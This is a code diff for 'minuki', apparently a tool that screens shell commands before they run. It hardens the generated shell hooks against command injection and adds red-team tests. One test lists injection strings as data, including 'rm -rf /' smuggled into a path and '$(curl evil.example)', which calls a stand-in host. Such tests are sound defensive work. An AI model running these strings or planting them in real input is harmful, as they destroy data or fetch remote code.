@@ -26,9 +26,26 @@ impl HookShell {
     }
 }
 
+/// Reject shell metacharacters in the binary path embedded into generated shell hooks.
+pub fn validate_minuki_bin(minuki_bin: &str) -> Result<(), String> {
+    if minuki_bin.trim().is_empty() {
+        return Err("hook --bin path cannot be empty".to_string());
+    }
+    if minuki_bin
+        .chars()
+        .any(|c| matches!(c, '"' | '\'' | '`' | '$' | ';' | '|' | '&' | '\n' | '\r' | '\0'))
+    {
+        return Err(format!(
+            "refusing unsafe shell characters in --bin path: {minuki_bin:?}"
+        ));
+    }
+    Ok(())
+}
+
 /// Generate the shell-specific Enter-key pre-exec hook script.
 /// Intercepts the command buffer before the shell parses or executes it, running
 /// `minuki check --stdin --quiet --fail-on high` in < 1 ms.
+/// Fails open if the `minuki` binary is missing (only blocks on explicit exit code 2).
 pub fn render_hook_script(shell: HookShell, minuki_bin: &str) -> String {
     match shell {
         HookShell::Bash => format!(
@@ -37,9 +54,9 @@ pub fn render_hook_script(shell: HookShell, minuki_bin: &str) -> String {
 _minuki_preexec_bash() {{
   local line="$READLINE_LINE"
   [ "${{#line}}" -lt 8 ] && return 0
-  if printf '%s' "$line" | "{minuki_bin}" check --stdin --quiet --fail-on high 2>/dev/null; then
-    return 0
-  fi
+  printf '%s' "$line" | "{minuki_bin}" check --stdin --quiet --fail-on high 2>/dev/null
+  local rc=$?
+  [ "$rc" -ne 2 ] && return 0
   printf '\n' >&2
   printf '%s' "$line" | "{minuki_bin}" check --stdin >&2
   local ans=""
@@ -56,8 +73,10 @@ _minuki_preexec_bash() {{
   esac
 }}
 if [[ $- == *i* ]]; then
+  bind '"\C-x\C-j": accept-line'
   bind -x '"\C-x\C-m": _minuki_preexec_bash'
-  bind '"\C-m": "\C-x\C-m\C-j"'
+  bind '"\C-m": "\C-x\C-m\C-x\C-j"'
+  bind '"\C-j": "\C-x\C-m\C-x\C-j"'
 fi
 {END_MARKER}"#
         ),
@@ -67,7 +86,8 @@ fi
 _minuki_accept_line() {{
   local line="$BUFFER"
   if (( ${{#line}} >= 8 )); then
-    if ! printf '%s' "$line" | "{minuki_bin}" check --stdin --quiet --fail-on high 2>/dev/null; then
+    printf '%s' "$line" | "{minuki_bin}" check --stdin --quiet --fail-on high 2>/dev/null
+    if (( $? == 2 )); then
       printf '\n' >&2
       printf '%s' "$line" | "{minuki_bin}" check --stdin >&2
       local ans=""
@@ -96,7 +116,8 @@ fi
 function _minuki_accept_line
   set -l line (commandline)
   if test (string length -- "$line") -ge 8
-    if not printf '%s' "$line" | "{minuki_bin}" check --stdin --quiet --fail-on high 2>/dev/null
+    printf '%s' "$line" | "{minuki_bin}" check --stdin --quiet --fail-on high 2>/dev/null
+    if test $status -eq 2
       printf '\n' >&2
       printf '%s' "$line" | "{minuki_bin}" check --stdin >&2
       read -l -P '[minuki] Command blocked. Run anyway? [y/N] ' ans </dev/tty
@@ -251,6 +272,7 @@ pub fn install_hook_to_path(
     minuki_bin: &str,
     dry_run: bool,
 ) -> Result<String, String> {
+    validate_minuki_bin(minuki_bin)?;
     let block = render_hook_script(shell, minuki_bin);
     let existing = if path.exists() {
         fs::read_to_string(path).map_err(|e| format!("failed to read {}: {e}", path.display()))?
@@ -303,6 +325,47 @@ mod tests {
 
         let removed = remove_hook_block(&twice);
         assert_eq!(removed, orig, "uninstall must restore exact original file");
+    }
+
+    #[test]
+    fn redteam_validate_minuki_bin_rejects_shell_injection() {
+        for bad in [
+            "",
+            "minuki\"; rm -rf / #",
+            "$(curl evil.example)",
+            "`whoami`",
+            "minuki;id",
+            "minuki|sh",
+            "minuki\nid",
+        ] {
+            assert!(
+                validate_minuki_bin(bad).is_err(),
+                "expected injection rejection for {bad:?}"
+            );
+        }
+        for good in [
+            "minuki",
+            "/home/arun/.local/bin/minuki",
+            r"C:\Users\Arun\AppData\Local\Programs\Minuki\minuki.exe",
+        ] {
+            assert!(validate_minuki_bin(good).is_ok(), "unexpected reject: {good:?}");
+        }
+    }
+
+    #[test]
+    fn redteam_hooks_only_block_on_exit_code_2_and_guard_ctrl_j() {
+        let bash = render_hook_script(HookShell::Bash, "minuki");
+        assert!(bash.contains("[ \"$rc\" -ne 2 ]"));
+        assert!(bash.contains(r#"bind '"\C-j": "\C-x\C-m\C-x\C-j"'"#));
+
+        let zsh = render_hook_script(HookShell::Zsh, "minuki");
+        assert!(zsh.contains("(( $? == 2 ))"));
+
+        let fish = render_hook_script(HookShell::Fish, "minuki");
+        assert!(fish.contains("test $status -eq 2"));
+
+        let ps = render_hook_script(HookShell::Powershell, "minuki.exe");
+        assert!(ps.contains("$LASTEXITCODE -eq 2"));
     }
 
     #[cfg(unix)]
